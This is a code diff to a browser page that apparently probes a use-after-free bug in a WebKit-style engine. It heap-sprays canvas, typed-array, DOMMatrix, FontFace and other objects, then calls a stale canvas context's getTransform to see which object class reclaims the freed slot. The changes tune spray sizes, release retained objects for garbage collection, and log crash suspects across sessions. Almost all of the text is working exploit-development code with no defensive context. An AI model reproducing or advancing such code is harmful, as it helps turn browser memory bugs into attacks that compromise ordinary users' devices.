@@ -35,7 +35,7 @@ function getParam(n) {
 var LOGKEY = 'p570_log_v1';
 var DONEKEY = 'p570_done_v1';
 var BEACON = getParam('beacon');
-var SPRAY = parseInt(getParam('n') || '64', 10);
+var SPRAY = parseInt(getParam('n') || '24', 10);
 var ONLY = getParam('cls');
 var logEl = document.getElementById('log');
 var statusEl = document.getElementById('status');
@@ -99,7 +99,7 @@ var classes = {
   }},
   ctx: { alloc: function () {
     var a = [];
-    for (var i = 0; i < SPRAY; i++) {
+    for (var i = 0; i < Math.max(SPRAY, 40); i++) {
       var c = document.createElement('canvas'); c.width = 1; c.height = 1;
       var x = c.getContext('2d');
       if (x) { x.setTransform(SA, SB, SC, SD, SE, SF); a.push(x); retained.push(c, x); }
@@ -108,14 +108,14 @@ var classes = {
   }},
   typed300: { alloc: function () { return typedSpray(0x300); } },
   typed100: { alloc: function () { return typedSpray(0x100); } },
-  typed800: { alloc: function () { return typedSpray(0x800); } },
+  typed800: { alloc: function () { return typedSpray(0x800, Math.min(SPRAY, 8)); } },
   imagedata: { alloc: function () {
     var a = [];
     for (var i = 0; i < SPRAY; i++) {
       try {
         var d = new ImageData(1, 1);
         d.data[0] = 0x41; d.data[1] = 0x42; d.data[2] = 0x43; d.data[3] = 0xff;
-        a.push(d); retained.push(d);
+        a.push(d);
       } catch (e) {}
     }
     return a;
@@ -128,7 +128,7 @@ var classes = {
         m.m11 = MK; m.m12 = MK; m.m13 = MK; m.m14 = MK;
         m.m21 = MK; m.m22 = MK; m.m23 = MK; m.m24 = MK;
         m.m41 = MK; m.m42 = MK;
-        a.push(m); retained.push(m);
+        a.push(m);
       } catch (e) {}
     }
     return a;
@@ -140,7 +140,7 @@ var classes = {
         var s = document.createElement('div').style;
         s.width = MK + 'px'; s.height = MK + 'px'; s.opacity = '0.5';
         s.zIndex = '1313'; s.marginLeft = MK + 'px';
-        a.push(s); retained.push(s);
+        a.push(s);
       } catch (e) {}
     }
     return a;
@@ -150,7 +150,7 @@ var classes = {
     for (var i = 0; i < SPRAY; i++) {
       try {
         var f = new FontFace('pf' + i, 'local(Arial)');
-        a.push(f); retained.push(f);
+        a.push(f);
       } catch (e) {}
     }
     return a;
@@ -161,7 +161,7 @@ var classes = {
       try {
         var p = new Path2D();
         p.rect(0, 0, MK, MK);
-        a.push(p); retained.push(p);
+        a.push(p);
       } catch (e) {}
     }
     return a;
@@ -174,7 +174,7 @@ var classes = {
       try {
         var gr = g.createLinearGradient(0, 0, MK, MK);
         gr.addColorStop(0, '#414243'); gr.addColorStop(1, '#a1a2a3');
-        a.push(gr); retained.push(gr);
+        a.push(gr);
       } catch (e) {}
     }
     retained.push(c, g);
@@ -185,7 +185,7 @@ var classes = {
     var c = document.createElement('canvas'); c.width = 1; c.height = 1;
     var g = c.getContext('2d');
     for (var i = 0; i < SPRAY; i++) {
-      try { a.push(g.createPattern(c, 'repeat')); retained.push(a[a.length - 1]); }
+      try { a.push(g.createPattern(c, 'repeat')); }
       catch (e) {}
     }
     retained.push(c, g);
@@ -193,14 +193,14 @@ var classes = {
   }}
 };
 
-function typedSpray(size) {
+function typedSpray(size, cnt) {
   var a = [];
-  for (var i = 0; i < SPRAY; i++) {
+  for (var i = 0; i < (cnt || SPRAY); i++) {
     try {
       var u = new Uint8Array(size);
       var f = new Float64Array(u.buffer);
       for (var k = 0; k < f.length; k++) f[k] = MK;
-      a.push(u); retained.push(u);
+      a.push(u);
     } catch (e) {}
   }
   return a;
@@ -221,7 +221,9 @@ function probeClass(name, fn) {
   var objs = [];
   try { objs = fn(); } catch (e) { emit('ALLOC-ERR', name + ' ' + e); }
   emit('SPRAYED', name + ' n=' + (objs ? objs.length : 0));
-  /* the risky part: drive the stale wrapper; localstorage already has the class name */
+  /* mark the class as the likely suspect before the stale call: a WebProcess
+     crash from here on means this class reclaimed the slot */
+  try { localStorage.setItem('p570_current', name); } catch (e) {}
   var m = null;
   try { m = r.inner.getTransform(); } catch (e) { emit('READ-ERR', name + ' ' + e); }
   if (m) {
@@ -259,6 +261,8 @@ function probeClass(name, fn) {
     }
   } catch (e) { emit('CHK-ERR', name + ' ' + e); }
   emit('ALIVE', name);
+  try { localStorage.removeItem('p570_current'); } catch (e) {}
+  objs = null;
   return true;
 }
 
@@ -266,17 +270,29 @@ function probeClass(name, fn) {
   emit('START', 'ua=' + navigator.userAgent.slice(0, 80) + ' spray=' + SPRAY);
   var names = ONLY ? [ONLY] : Object.keys(classes);
   var done = doneList();
+  try {
+    var cur = localStorage.getItem('p570_current');
+    if (cur && done.indexOf(cur) < 0) {
+      emit('SUSPECT', cur + ' (previous session died at its stale call)');
+      markDone(cur);
+      done = doneList();
+    }
+  } catch (e) {}
   emit('RESUME', 'done=[' + done.join(',') + ']');
-  for (var i = 0; i < names.length; i++) {
-    var name = names[i];
-    if (!classes[name]) { emit('NO-CLASS', name); continue; }
-    if (done.indexOf(name) >= 0) { emit('SKIP', name); continue; }
-    var ok = probeClass(name, classes[name].alloc);
-    if (!ok) continue;
-    markDone(name);
-    emit('DONE-CLASS', name);
+  var i = 0;
+  function step() {
+    while (i < names.length) {
+      var name = names[i++];
+      if (!classes[name]) { emit('NO-CLASS', name); continue; }
+      if (done.indexOf(name) >= 0) { emit('SKIP', name); continue; }
+      var ok = probeClass(name, classes[name].alloc);
+      if (ok) { markDone(name); emit('DONE-CLASS', name); }
+      setTimeout(step, 40);   /* let GC reclaim the sprayed class */
+      return;
+    }
+    emit('ALL-DONE', 'classes tested; reopen with ?cls=<name> to retry one');
   }
-  emit('ALL-DONE', 'classes tested; reopen with ?cls=<name> to retry one');
+  step();
 })();
 </script>
 </body>
